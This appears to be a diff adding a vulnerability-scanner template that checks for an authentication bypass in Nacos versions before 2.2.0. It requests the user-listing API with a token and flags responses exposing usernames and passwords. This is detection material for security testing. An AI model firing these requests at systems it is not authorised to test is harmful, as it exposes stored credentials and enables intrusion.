@@ -1,0 +1,31 @@
+id: nacos-authentication-bypass
+info:
+  name: Nacos < 2.2.0 - Authentication Bypass
+  severity: critical
+  tags:
+  - auth-bypass
+  - nacos
+  - misconfig
+  - jwt
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/nacos/v1/auth/users?pageNo=1&pageSize=10&accessToken={{token}}'
+  - '{{BaseURL}}/v1/auth/users?pageNo=1&pageSize=10&accessToken={{token}}'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '"username":'
+    - '"password":'
+  - type: word
+    part: header
+    condition: or
+    words:
+    - application/json
+  - type: status
+    status:
+    - 200
